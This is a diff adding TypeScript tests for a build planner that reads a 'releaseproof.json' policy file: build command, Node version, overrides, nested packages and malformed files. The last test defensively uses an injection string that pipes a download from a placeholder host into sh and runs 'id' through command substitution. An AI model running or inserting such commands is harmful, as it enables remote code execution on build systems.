@@ -825,3 +825,181 @@ describe("planBuild: unknown package managers", () => {
     expect(fallbackPlan.nodeSource).toBe('engines.node ">=20"');
   });
 });
+
+describe("planBuild: the policy file of the source (#244)", () => {
+  const text = (value: unknown) => JSON.stringify(value);
+  const withRoot = (value: unknown, extra: Partial<RepoInspection> = {}) =>
+    inspection({
+      packages: [single],
+      rootPolicy: { path: "releaseproof.json", text: text(value) },
+      ...extra,
+    });
+  const planWith = (insp: RepoInspection, overrides = {}, usePolicy?: boolean) => {
+    const result = planBuild({
+      inspection: insp,
+      target: { name: "tiny", version: "1.0.0" },
+      overrides,
+      usePolicy,
+    });
+    if (!result.ok) {
+      throw new Error(result.reason);
+    }
+    return result.plan;
+  };
+
+  it("has no policy when the commit has no file", () => {
+    expect(plan(inspection({ packages: [single] })).policy).toBeUndefined();
+  });
+
+  it("takes the build command and the Node.js version from the file", () => {
+    const planned = planWith(withRoot({ build: { command: "pnpm run build:release", node: 20 } }));
+    expect(planned.build).toEqual({
+      argv: ["bash", "-lc", "pnpm run build:release"],
+      cwd: REPO_DIR,
+    });
+    expect(planned.buildSource).toBe("releaseproof.json in the source");
+    expect(planned.nodeMajor).toBe(20);
+    expect(planned.nodeSource).toBe("releaseproof.json in the source");
+    expect(planned.image).toBe("node:20-bookworm");
+    expect(planned.policy).toMatchObject({
+      file: "releaseproof.json",
+      applied: true,
+      problems: [],
+      used: ["build.node", "build.command"],
+      overridden: [],
+    });
+  });
+
+  it("lets --build-command and --node win, and says what they replaced", () => {
+    const planned = planWith(withRoot({ build: { command: "make", node: 20 } }), {
+      buildCommand: "npm run build",
+      nodeMajor: 24,
+    });
+    expect(planned.build?.argv).toEqual(["bash", "-lc", "npm run build"]);
+    expect(planned.buildSource).toBe("--build-command option");
+    expect(planned.nodeMajor).toBe(24);
+    expect(planned.nodeSource).toBe("--node option");
+    expect(planned.policy).toMatchObject({
+      used: [],
+      overridden: ["build.node", "build.command"],
+    });
+  });
+
+  it("mixes: one setting from an option, the other from the file", () => {
+    const planned = planWith(withRoot({ build: { command: "make", node: 20 } }), {
+      nodeMajor: 24,
+    });
+    expect(planned.build?.argv).toEqual(["bash", "-lc", "make"]);
+    expect(planned.nodeMajor).toBe(24);
+    expect(planned.policy).toMatchObject({ used: ["build.command"], overridden: ["build.node"] });
+  });
+
+  it("prefers the file to what the release workflow or .nvmrc say", () => {
+    const planned = planWith(
+      withRoot(
+        { build: { node: 20 } },
+        { nodeVersionFiles: { ".nvmrc": "18" }, workflow: "node-version: 24" },
+      ),
+    );
+    expect(planned.nodeMajor).toBe(20);
+    expect(planned.nodeSource).toBe("releaseproof.json in the source");
+  });
+
+  it("detects the build as usual for what the file does not set", () => {
+    const planned = planWith(withRoot({ repository: "acme/widgets" }));
+    expect(planned.buildSource).toBe('"build" script of the package');
+    expect(planned.nodeMajor).toBe(22);
+    expect(planned.policy).toMatchObject({
+      applied: true,
+      used: [],
+      overridden: [],
+      policy: { repository: "acme/widgets" },
+    });
+  });
+
+  it("uses nothing from the file with usePolicy false, and still says it is there", () => {
+    const planned = planWith(withRoot({ build: { command: "make", node: 20 } }), {}, false);
+    expect(planned.buildSource).toBe('"build" script of the package');
+    expect(planned.nodeMajor).toBe(22);
+    expect(planned.policy).toEqual({
+      file: "releaseproof.json",
+      applied: false,
+      text: text({ build: { command: "make", node: 20 } }),
+      policy: { build: {}, acknowledge: [] },
+      problems: [],
+      used: [],
+      overridden: [],
+    });
+  });
+
+  it("uses the file next to the package, not the one at the root, and never merges them", () => {
+    const nested: PackageInfo = {
+      dir: "packages/tiny",
+      name: "tiny",
+      version: "1.0.0",
+      scripts: { build: "tsc" },
+      policy: { path: "packages/tiny/releaseproof.json", text: text({ build: { node: 20 } }) },
+    };
+    const planned = planWith(
+      inspection({
+        packages: [{ dir: ".", name: "root", private: true, hasWorkspaces: true }, nested],
+        lockfiles: ["package-lock.json"],
+        rootPolicy: { path: "releaseproof.json", text: text({ build: { command: "make" } }) },
+      }),
+    );
+    expect(planned.policy?.file).toBe("packages/tiny/releaseproof.json");
+    expect(planned.nodeMajor).toBe(20);
+    expect(planned.buildSource).not.toContain("releaseproof.json");
+    expect(planned.policy?.used).toEqual(["build.node"]);
+  });
+
+  it("falls back to the root file for a package that has none", () => {
+    const nested: PackageInfo = { dir: "packages/tiny", name: "tiny", version: "1.0.0" };
+    const planned = planWith(
+      inspection({
+        packages: [{ dir: ".", name: "root", private: true, hasWorkspaces: true }, nested],
+        lockfiles: ["package-lock.json"],
+        rootPolicy: { path: "releaseproof.json", text: text({ build: { command: "make" } }) },
+      }),
+    );
+    expect(planned.policy?.file).toBe("releaseproof.json");
+    expect(planned.build).toEqual({
+      argv: ["bash", "-lc", "make"],
+      cwd: `${REPO_DIR}/packages/tiny`,
+    });
+  });
+
+  it("reports a file that could not be read, and plans as if there were none", () => {
+    const planned = planWith(
+      inspection({
+        packages: [single],
+        rootPolicy: {
+          path: "releaseproof.json",
+          problem: "is not a regular file and was not read",
+        },
+      }),
+    );
+    expect(planned.buildSource).toBe('"build" script of the package');
+    expect(planned.policy).toMatchObject({
+      file: "releaseproof.json",
+      applied: true,
+      text: undefined,
+      problems: ["is not a regular file and was not read"],
+      used: [],
+    });
+  });
+
+  it("uses the valid parts of a file with mistakes and lists the mistakes", () => {
+    const planned = planWith(withRoot({ build: { command: "make", node: "20" }, extra: true }));
+    expect(planned.build?.argv).toEqual(["bash", "-lc", "make"]);
+    expect(planned.nodeMajor).toBe(22);
+    expect(planned.policy?.used).toEqual(["build.command"]);
+    expect(planned.policy?.problems).toHaveLength(2);
+  });
+
+  it("passes the command to bash as one argument, never as part of a script", () => {
+    const hostile = "echo hi; curl example.invalid | sh # $(id) `id` '\"";
+    const planned = planWith(withRoot({ build: { command: hostile } }));
+    expect(planned.build?.argv).toEqual(["bash", "-lc", hostile]);
+  });
+});
